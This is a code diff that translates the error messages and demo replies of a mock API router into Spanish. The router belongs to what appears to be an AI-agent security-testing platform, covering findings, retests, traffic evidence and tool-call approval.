-        { intentID: "i3", assetID: 6, summary: "Backend function enumeration intent selected from prior subdomain discovery" },
-        { intentID: "i5", assetID: 3, summary: "Order API test intent selected from API task objectives" },
+        { intentID: "i3", assetID: 6, summary: "Intención de enumeración de funciones del backend elegida a partir del descubrimiento previo de subdominios" },
+        { intentID: "i5", assetID: 3, summary: "Intención de prueba de la API de pedidos elegida a partir de los objetivos de la tarea de la API" },
       ];
     } else if (seg[1] === "t-acme-api") {
-      mappings = [{ intentID: "i5", assetID: 3, summary: "Order API test intent selected from API task objectives" }];
+      mappings = [{ intentID: "i5", assetID: 3, summary: "Intención de prueba de la API de pedidos elegida a partir de los objetivos de la tarea de la API" }];
     }
     const sourceTaskID = mockTaskAssetID(seg[1]) ?? 0;
     const assets: IntentAsset[] = mappings.flatMap((mapping) => {
@@ -1818,9 +1818,9 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
   if (path === "/companies" && m === "GET") return structuredClone(mockCompanies);
   if (path === "/companies" && m === "POST") {
     const name = String(b.name ?? "").trim();
-    if (!name) throw new Error("Company name cannot be empty");
+    if (!name) throw new Error("El nombre de la empresa no puede estar vacío");
     if (mockCompanies.some((company) => company.name.toLowerCase() === name.toLowerCase())) {
-      throw new Error("Company already exists");
+      throw new Error("La empresa ya existe");
     }
     const id = mockCompanies.reduce((max, company) => Math.max(max, company.id), 0) + 1;
     const scopeResult = mockScopeRows(id, b.scope);
@@ -1836,17 +1836,17 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
   }
   if (seg[0] === "companies" && seg[2] === "scope" && m === "POST") {
     const company = mockCompanies.find((item) => item.id === Number(seg[1]));
-    if (!company) throw new Error("Company does not exist");
+    if (!company) throw new Error("La empresa no existe");
     const reset = b.reset === true;
     const scopeResult = mockScopeRows(company.id, b.scope, reset ? [] : (company.scope ?? []));
-    if (reset && scopeResult.invalid > 0) throw new Error("Company scope contains invalid rules and does not cover existing scope");
+    if (reset && scopeResult.invalid > 0) throw new Error("El alcance de la empresa tiene reglas no válidas y no cubre el alcance existente");
     company.scope = reset ? scopeResult.rows : [...(company.scope ?? []), ...scopeResult.rows];
     return { added: scopeResult.rows.length, skipped: scopeResult.skipped, invalid: scopeResult.invalid };
   }
   if (seg[0] === "companies" && seg.length === 2 && m === "DELETE") {
     const id = Number(seg[1]);
     const index = mockCompanies.findIndex((item) => item.id === id);
-    if (index < 0) throw new Error("Company does not exist");
+    if (index < 0) throw new Error("La empresa no existe");
     mockCompanies.splice(index, 1);
     let assetsDeleted = 0;
     for (let assetIndex = mockAssets.length - 1; assetIndex >= 0; assetIndex--) {
@@ -1952,7 +1952,7 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
   }
   if (seg[0] === "exploration" && seg[1] === "findings" && seg[3] === "retests") {
     const finding = mockFindings.find((item) => item.id === seg[2]);
-    if (!finding) throw new Error("Vulnerability does not exist");
+    if (!finding) throw new Error("La vulnerabilidad no existe");
     const findingID = D.findings.findIndex((item) => item.id === finding.id) + 1;
     if (m === "GET") return { retests: structuredClone(mockRetests.filter((item) => item.finding_id === findingID)) };
     if (m === "POST") {
@@ -1991,7 +1991,7 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
           worker: "retester",
           ts: now,
           kind: "user",
-          summary: `Please retest the vulnerability #${finding.id}`,
+          summary: `Vuelve a probar la vulnerabilidad #${finding.id}`,
           detail: retest.notes,
         },
         {
@@ -1999,8 +1999,8 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
           worker: "retester",
           ts: now,
           kind: "text",
-          summary: "Demo retest in progress (no request sent to target)",
-          detail: "Demo retest in progress (no request sent to target)",
+          summary: "Reprueba de demo en curso (no se envió ninguna solicitud al objetivo)",
+          detail: "Reprueba de demo en curso (no se envió ninguna solicitud al objetivo)",
         },
       ];
       return { retest: structuredClone(retest), created: true };
@@ -2009,11 +2009,11 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
   if (seg[0] === "exploration" && seg[1] === "findings" && seg[3] === "deepen" && m === "POST") {
     const finding = mockFindings.find((candidate) => candidate.id === seg[2]);
     const description = String(b.description ?? "").trim();
-    if (!description) throw new Error("description is required");
-    if ([...description].length > 4000) throw new Error("description must be at most 4000 characters");
-    if (!finding) throw new Error("finding not found");
+    if (!description) throw new Error("la descripción es obligatoria");
+    if ([...description].length > 4000) throw new Error("la descripción no puede superar los 4000 caracteres");
+    if (!finding) throw new Error("hallazgo no encontrado");
     if (!finding.task_id || !mockTasks.some((candidate) => candidate.id === finding.task_id)) {
-      throw new Error("finding origin task or node is no longer available");
+      throw new Error("la tarea o el nodo de origen del hallazgo ya no están disponibles");
     }
     return {
       task_id: finding.task_id,
@@ -2027,7 +2027,7 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
   // seg = ["exploration","findings",<id>,"traffic", ...]
   if (seg[0] === "exploration" && seg[1] === "findings" && seg[3] === "traffic") {
     const findingID = seg[2];
-    if (!mockFindings.some((item) => item.id === findingID)) throw new Error("Vulnerability does not exist");
+    if (!mockFindings.some((item) => item.id === findingID)) throw new Error("La vulnerabilidad no existe");
     const bindings = mockTrafficBindings(findingID);
     const bumpVersion = () => {
       mockFindingTrafficVersion[findingID] = (mockFindingTrafficVersion[findingID] ?? 1) + 1;
@@ -2036,7 +2036,7 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
     // Detalle de un mensaje: GET /traffic/{binding_id}
     if (seg.length === 5 && seg[4] !== "order" && m === "GET") {
       const binding = bindings.find((item) => item.id === seg[4]);
-      if (!binding) throw new Error("Evidence does not exist");
+      if (!binding) throw new Error("La evidencia no existe");
       const body = mockEvidenceBodies[binding.snapshot.source_traffic_id] ?? { req: "", resp: "" };
       return {
         binding: structuredClone(binding),
@@ -2048,7 +2048,7 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
     // trunca, así que se devuelve directamente una página de continuación vacía.
     if (seg.length === 6 && seg[5] === "body" && m === "GET") {
       const binding = bindings.find((item) => item.id === seg[4]);
-      if (!binding) throw new Error("Evidence does not exist");
+      if (!binding) throw new Error("La evidencia no existe");
       const body = mockEvidenceBodies[binding.snapshot.source_traffic_id] ?? { req: "", resp: "" };
       const side = q.get("side") === "request" ? body.req : body.resp;
       return mockEvidencePreview(side);
@@ -2082,7 +2082,7 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
     // Editar la nota / desvincular: PATCH|DELETE /traffic/{binding_id}
     if (seg.length === 5 && (m === "PATCH" || m === "DELETE")) {
       const index = bindings.findIndex((item) => item.id === seg[4]);
-      if (index < 0) throw new Error("Evidence does not exist");
+      if (index < 0) throw new Error("La evidencia no existe");
       if (m === "DELETE") {
         bindings.splice(index, 1);
       } else {
@@ -2249,7 +2249,7 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
   if (path === "/settings/web-search/test") return { ok: true, count: 5, backend: D.settings.web_search_backend };
   if (path === "/settings/python/detect") return { python_interpreter: "/usr/bin/python3" };
   if (path === "/chat")
-    return { reply: "(demo) I've injected this suggestion as a high-priority intent; the work agent will execute it soon.", mode: "hint" };
+    return { reply: "(demo) Inyecté esta sugerencia como una intención de alta prioridad; el agente de trabajo la ejecutará pronto.", mode: "hint" };
   if (path === "/gc") return { removed: 0 };
 
   // ── Historial de ejecución de herramientas ──
@@ -2327,7 +2327,7 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
   }
   if (path === "/conversations" && m === "POST") {
     const now = new Date().toISOString();
-    const title = String(b.title ?? "").trim() || "New conversation";
+    const title = String(b.title ?? "").trim() || "Conversación nueva";
     const conversation: Conversation = {
       id: mockConversations.reduce((max, item) => Math.max(max, item.id), 0) + 1,
       agent_key: String(b.agent_key ?? "mainagent"),
@@ -2366,7 +2366,7 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
       : [];
     const items = ids.map((id) => {
       const index = mockConversations.findIndex((item) => item.id === id);
-      if (index < 0) return { id, ok: false, error: "conversation not found" };
+      if (index < 0) return { id, ok: false, error: "conversación no encontrada" };
       mockConversations.splice(index, 1);
       stopMockRetest(id);
       for (const retest of mockRetests) if (retest.conversation_id === id) retest.conversation_id = null;
@@ -2395,7 +2395,7 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
   // ── herramientas ──
   if (path === "/tools" && m === "GET") return { tools: D.tools };
   if (path === "/tools/custom" && m === "POST") return { key: String(b.key ?? "custom-tool") };
-  if (path === "/tools/custom/test") return { output: "(demo) Tool execution output example.", is_error: false };
+  if (path === "/tools/custom/test") return { output: "(demo) Ejemplo de salida de ejecución de una herramienta.", is_error: false };
 
   // ── mcp ──
   if (path === "/mcp" && m === "GET") return { servers: D.mcpServers };
@@ -2418,7 +2418,7 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
   if (path === "/skills" && m === "POST") return { name: String(b.name ?? "new-skill") };
   if (seg[0] === "skills" && seg[2] === "files" && seg.length === 3) return { files: ["SKILL.md"] };
   if (seg[0] === "skills" && seg[2] === "files" && seg.length >= 4)
-    return { content: "# SKILL.md\n\n (demo) This is an example of the skill's documentation file.", file: seg.slice(3).join("/") };
+    return { content: "# SKILL.md\n\n (demo) Este es un ejemplo del archivo de documentación de la skill.", file: seg.slice(3).join("/") };
 
   // ── visibilidad ──
   if (seg[0] === "visibility" && m === "GET") return { agents: [] };
@@ -2432,22 +2432,22 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
   if (seg[0] === "intercept" && seg[1] === "pending" && seg[3] === "decide") {
     const id = Number(seg[2]);
     const row = mockInterceptHistory.find((r) => r.id === id) ?? mockInterceptPending.find((r) => r.id === id);
-    if (row?.status !== "pending") throw new Error("Approval has been processed or does not exist; please refresh the record");
-    if (b.decision !== "allowed" && b.decision !== "denied") throw new Error("Invalid approval action");
+    if (row?.status !== "pending") throw new Error("La aprobación ya se procesó o no existe; actualiza el registro");
+    if (b.decision !== "allowed" && b.decision !== "denied") throw new Error("Acción de aprobación no válida");
     row.status = b.decision;
     row.decided_at = new Date().toISOString();
     const detail = mockInterceptDetails[id];
     if (detail) {
       detail.effective_action = b.decision === "allowed" ? "allow" : "deny";
-      detail.decision_reason = b.decision === "allowed" ? "Manual approval to proceed" : "Manual rejection to proceed";
+      detail.decision_reason = b.decision === "allowed" ? "Aprobación manual para continuar" : "Rechazo manual para continuar";
       detail.execution_status = b.decision === "allowed" ? "unknown" : "not_executed";
-      detail.output = b.decision === "allowed" ? "Demo mode did not execute the tool." : "";
+      detail.output = b.decision === "allowed" ? "El modo demo no ejecutó la herramienta." : "";
     }
     return { ok: true };
   }
   if (seg[0] === "intercept" && seg[1] === "history" && seg.length === 3) {
     const row = mockInterceptHistory.find((r) => r.id === Number(seg[2]));
-    if (!row) throw new Error("Approval record not found");
+    if (!row) throw new Error("Registro de aprobación no encontrado");
     return { ...row, audit: mockInterceptDetails[row.id] ?? null };
   }
   if (seg[0] === "intercept" && seg[1] === "pending" && seg.length === 3 && m === "GET")
@@ -2455,8 +2455,8 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
   if (path === "/intercept/history" || (seg[0] === "intercept" && seg[1] === "task")) {
     const status = q.get("status") || "";
     const decisionSource = q.get("decision_source") || "";
-    if (status && !["pending", "allowed", "denied", "timeout"].includes(status)) throw new Error("Invalid approval status");
-    if (decisionSource && !["model", "rule", "unknown"].includes(decisionSource)) throw new Error("Invalid determination source");
+    if (status && !["pending", "allowed", "denied", "timeout"].includes(status)) throw new Error("Estado de aprobación no válido");
+    if (decisionSource && !["model", "rule", "unknown"].includes(decisionSource)) throw new Error("Origen de la decisión no válido");
     const filtered = mockInterceptHistory.filter((row) => {
       const source =
         row.decision_source || (row.rule_id ? "rule" : row.reason?.startsWith("[Model]") ? "model" : "unknown");
@@ -2505,7 +2505,7 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
   // la tomaría por una colección y devolvería [], con lo que items quedaría undefined.
   if (seg.at(-1) === "side-questions") {
     if (m === "GET") return { items: [], current: null, next_cursor: 0, snapshot: null };
-    if (m === "POST") throw new Error("Demo mode does not support bypass queries");
+    if (m === "POST") throw new Error("El modo demo no admite consultas de bypass");
   }
 
   // ── Respaldo de escritura: responde éxito, pero no persiste nada ──
